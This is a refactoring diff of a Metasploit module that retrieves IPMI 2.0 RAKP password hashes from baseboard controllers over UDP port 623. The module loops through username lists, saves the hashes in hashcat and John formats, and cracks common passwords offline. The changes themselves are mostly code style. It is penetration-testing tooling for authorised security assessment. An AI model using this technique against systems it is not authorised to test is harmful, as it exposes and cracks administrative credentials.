@@ -3,6 +3,7 @@
 # Current source: https://github.com/rapid7/metasploit-framework
 ##
 
+require 'English'
 class MetasploitModule < Msf::Auxiliary
   include Msf::Auxiliary::Report
   include Msf::Auxiliary::Scanner
@@ -10,12 +11,12 @@ class MetasploitModule < Msf::Auxiliary
   def initialize
     super(
       'Name' => 'IPMI 2.0 RAKP Remote SHA1 Password Hash Retrieval',
-      'Description' => %q|
+      'Description' => %q{
         This module identifies IPMI 2.0-compatible systems and attempts to retrieve the
         HMAC-SHA1 password hashes of default usernames. The hashes can be stored in a
         file using the OUTPUT_FILE option and then cracked using hmac_sha1_crack.rb
         in the tools subdirectory as well hashcat (cpu) 0.46 or newer using type 7300.
-        |,
+        },
       'Author' => [ 'Dan Farmer <zen[at]fish2.com>', 'hdm' ],
       'License' => MSF_LICENSE,
       'References' => [
@@ -32,20 +33,20 @@ class MetasploitModule < Msf::Auxiliary
       [
         Opt::RPORT(623),
         OptPath.new('USER_FILE', [
-          true, "File containing usernames, one per line",
+          true, 'File containing usernames, one per line',
           File.join(Msf::Config.install_root, 'data', 'wordlists', 'ipmi_users.txt')
         ]),
         OptPath.new('PASS_FILE', [
-          true, "File containing common passwords for offline cracking, one per line",
+          true, 'File containing common passwords for offline cracking, one per line',
           File.join(Msf::Config.install_root, 'data', 'wordlists', 'ipmi_passwords.txt')
         ]),
-        OptString.new('OUTPUT_HASHCAT_FILE', [false, "Save captured password hashes in hashcat format"]),
-        OptString.new('OUTPUT_JOHN_FILE', [false, "Save captured password hashes in john the ripper format"]),
-        OptBool.new('CRACK_COMMON', [true, "Automatically crack common passwords as they are obtained", true]),
-        OptInt.new('SESSION_RETRY_DELAY', [true, "Delay between session retries in seconds", 5]),
-        OptInt.new('SESSION_MAX_ATTEMPTS', [true, "Maximum number of session retries, required on certain BMCs (HP iLO 4, etc)", 5]),
-        OptEnum.new('AUTHENTICATION_ALGORITHM', [true, "RAKP autentication algorithm to use.", :SHA1, Rex::Proto::IPMI::AUTHENTICATION_ALGORITHMS.keys.collect { |k| k.to_s }]),
-        OptEnum.new('PRIVILEGE_LEVEL', [true, "RAKP user privilege level.", :ANY, Rex::Proto::IPMI::PRIVILEGE_LEVELS.keys.collect { |k| k.to_s }])
+        OptString.new('OUTPUT_HASHCAT_FILE', [false, 'Save captured password hashes in hashcat format']),
+        OptString.new('OUTPUT_JOHN_FILE', [false, 'Save captured password hashes in john the ripper format']),
+        OptBool.new('CRACK_COMMON', [true, 'Automatically crack common passwords as they are obtained', true]),
+        OptInt.new('SESSION_RETRY_DELAY', [true, 'Delay between session retries in seconds', 5]),
+        OptInt.new('SESSION_MAX_ATTEMPTS', [true, 'Maximum number of session retries, required on certain BMCs (HP iLO 4, etc)', 5]),
+        OptEnum.new('AUTHENTICATION_ALGORITHM', [true, 'RAKP autentication algorithm to use.', :SHA1, Rex::Proto::IPMI::AUTHENTICATION_ALGORITHMS.keys.collect(&:to_s)]),
+        OptEnum.new('PRIVILEGE_LEVEL', [true, 'RAKP user privilege level.', :ANY, Rex::Proto::IPMI::PRIVILEGE_LEVELS.keys.collect(&:to_s)])
       ]
     )
   end
@@ -70,35 +71,35 @@ class MetasploitModule < Msf::Auxiliary
     print_good("#{rhost}:#{rport} - IPMI - #{msg}")
   end
 
-  def run_host(ip)
-    ipmi_verbose("Sending IPMI probes")
+  def run_host(_ip)
+    ipmi_verbose('Sending IPMI probes')
 
     usernames = []
     passwords = []
 
     # Load up our username list (save on open fds)
-    ::File.open(datastore['USER_FILE'], "rb") do |fd|
+    ::File.open(datastore['USER_FILE'], 'rb') do |fd|
       fd.each_line do |line|
         usernames << line.strip
       end
     end
-    usernames << ""
+    usernames << ''
     usernames = usernames.uniq
 
     # Load up our password list (save on open fds)
-    ::File.open(datastore['PASS_FILE'], "rb") do |fd|
+    ::File.open(datastore['PASS_FILE'], 'rb') do |fd|
       fd.each_line do |line|
         passwords << line.gsub(/\r?\n?/, '')
       end
     end
-    passwords << ""
+    passwords << ''
     passwords = passwords.uniq
 
     delay_value = datastore['SESSION_RETRY_DELAY'].to_i
     max_session_attempts = datastore['SESSION_MAX_ATTEMPTS'].to_i
 
     self.udp_sock = Rex::Socket::Udp.create({ 'Context' => { 'Msf' => framework, 'MsfExploit' => self } })
-    add_socket(self.udp_sock)
+    add_socket(udp_sock)
 
     reported_vuln = false
     session_succeeded = false
@@ -126,14 +127,14 @@ class MetasploitModule < Msf::Auxiliary
         end
 
         unless r
-          ipmi_verbose("No response to IPMI open session request")
+          ipmi_verbose('No response to IPMI open session request')
           rakp = nil
           break
         end
 
         sess = process_opensession_reply(*r)
         unless sess
-          ipmi_verbose("Could not understand the response to the open session request")
+          ipmi_verbose('Could not understand the response to the open session request')
           rakp = nil
           break
         end
@@ -158,13 +159,13 @@ class MetasploitModule < Msf::Auxiliary
         end
 
         unless r
-          ipmi_verbose("No response to RAKP1 message")
+          ipmi_verbose('No response to RAKP1 message')
           next
         end
 
         rakp = process_rakp1_reply(*r)
         unless rakp
-          ipmi_error("Could not understand the response to the RAKP1 request")
+          ipmi_error('Could not understand the response to the RAKP1 request')
           rakp = nil
           break
         end
@@ -177,7 +178,7 @@ class MetasploitModule < Msf::Auxiliary
         end
 
         if rakp.error_code != 0
-          ipmi_error("Returned error code #{rakp.error_code} for username #{username}: #{Rex::Proto::IPMI::RMCP_ERRORS[rakp.error_code].to_s}")
+          ipmi_error("Returned error code #{rakp.error_code} for username #{username}: #{Rex::Proto::IPMI::RMCP_ERRORS[rakp.error_code]}")
           rakp = nil
           break
         end
@@ -191,7 +192,7 @@ class MetasploitModule < Msf::Auxiliary
 
         # Check if there is hash data
         # MD5 is 16 bytes instead of 20 for SHA1
-        if rakp.data.length < 56-4
+        if rakp.data.length < 56 - 4
           ipmi_error("Not enough hash data for username #{username}")
           rakp = nil
           break
@@ -219,10 +220,10 @@ class MetasploitModule < Msf::Auxiliary
         username
       )
 
-      sha1_salt = hmac_buffer.unpack("H*")[0]
-      hash = rakp_data.keac.unpack("H*")[0]
+      sha1_salt = hmac_buffer.unpack('H*')[0]
+      hash = rakp_data.keac.unpack('H*')[0]
 
-      if hash == "0000000000000000000000000000000000000000"
+      if hash == '0000000000000000000000000000000000000000'
         ipmi_error("Returned a bogus SHA1 hash for username #{username}")
         next
       end
@@ -237,13 +238,13 @@ class MetasploitModule < Msf::Auxiliary
       # Write the vulnerability to the database
       unless reported_vuln
         report_vuln(
-          :host => rhost,
-          :port => rport,
-          :proto => 'udp',
-          :sname => 'ipmi',
-          :name => 'IPMI 2.0 RMCP+ Authentication Password Hash Exposure',
-          :info => "Obtained password hash for user #{username}: #{sha1_salt}:#{hash}",
-          :refs => self.references
+          host: rhost,
+          port: rport,
+          proto: 'udp',
+          sname: 'ipmi',
+          name: 'IPMI 2.0 RMCP+ Authentication Password Hash Exposure',
+          info: "Obtained password hash for user #{username}: #{sha1_salt}:#{hash}",
+          refs: references
         )
         reported_vuln = true
       end
@@ -253,7 +254,7 @@ class MetasploitModule < Msf::Auxiliary
 
       passwords.uniq.each do |pass|
         pass = pass.strip
-        next unless pass.length > 0
+        next if pass.empty?
         next unless Rex::Proto::IPMI::Utils.verify_rakp_hmac(hmac_buffer, rakp_data.keac, pass, authentication_algorithm)
 
         ipmi_good("Hash for user '#{username}' matches password '#{pass}'")
@@ -265,21 +266,29 @@ class MetasploitModule < Msf::Auxiliary
     end
 
     if session_succeeded && !reported_vuln
-      ipmi_status("IPMI is up, but no username matched")
+      ipmi_status('IPMI is up, but no username matched')
     end
   end
 
-  def process_opensession_reply(data, shost, sport)
-    shost = shost.sub(/^::ffff:/, '')
-    info = Rex::Proto::IPMI::Open_Session_Reply.new.read(data) rescue nil
+  def process_opensession_reply(data, shost, _sport)
+    shost.sub(/^::ffff:/, '')
+    info = begin
+      Rex::Proto::IPMI::Open_Session_Reply.new.read(data)
+    rescue StandardError
+      nil
+    end
     return unless info && info.session_payload_type == Rex::Proto::IPMI::PAYLOAD_RMCPPLUSOPEN_REP
 
     info
   end
 
-  def process_rakp1_reply(data, shost, sport)
-    shost = shost.sub(/^::ffff:/, '')
-    info = Rex::Proto::IPMI::RAKP2.new.read(data) rescue nil
+  def process_rakp1_reply(data, shost, _sport)
+    shost.sub(/^::ffff:/, '')
+    info = begin
+      Rex::Proto::IPMI::RAKP2.new.read(data)
+    rescue StandardError
+      nil
+    end
     return unless info && info.session_payload_type == Rex::Proto::IPMI::PAYLOAD_RAKP2
 
     info
@@ -287,14 +296,14 @@ class MetasploitModule < Msf::Auxiliary
 
   def write_output_files(rhost, username, sha1_salt, sha1_hash)
     if datastore['OUTPUT_HASHCAT_FILE']
-      ::File.open(datastore['OUTPUT_HASHCAT_FILE'], "ab") do |fd|
+      ::File.open(datastore['OUTPUT_HASHCAT_FILE'], 'ab') do |fd|
         fd.write("#{rhost} #{username}:#{sha1_salt}:#{sha1_hash}\n")
         fd.flush
       end
     end
 
     if datastore['OUTPUT_JOHN_FILE']
-      ::File.open(datastore['OUTPUT_JOHN_FILE'], "ab") do |fd|
+      ::File.open(datastore['OUTPUT_JOHN_FILE'], 'ab') do |fd|
         fd.write("#{rhost} #{username}:$rakp$#{sha1_salt}$#{sha1_hash}\n")
         fd.flush
       end
@@ -313,12 +322,12 @@ class MetasploitModule < Msf::Auxiliary
 
   def report_hash(user, hash)
     credential_data = {
-      module_fullname: self.fullname,
+      module_fullname: fullname,
       origin_type: :service,
       private_data: hash,
       private_type: :nonreplayable_hash,
       jtr_format: 'rakp',
-      username: user,
+      username: user
     }.merge(service_data)
 
     login_data = {
@@ -347,12 +356,10 @@ class MetasploitModule < Msf::Auxiliary
   attr_accessor :udp_sock
 
   def udp_send(data)
-    begin
-      udp_sock.sendto(data, rhost, datastore['RPORT'], 0)
-    rescue ::Interrupt
-      raise $!
-    rescue ::Exception
-    end
+    udp_sock.sendto(data, rhost, datastore['RPORT'], 0)
+  rescue ::Interrupt
+    raise $ERROR_INFO
+  rescue ::Exception
   end
 
   def udp_recv(timeo)
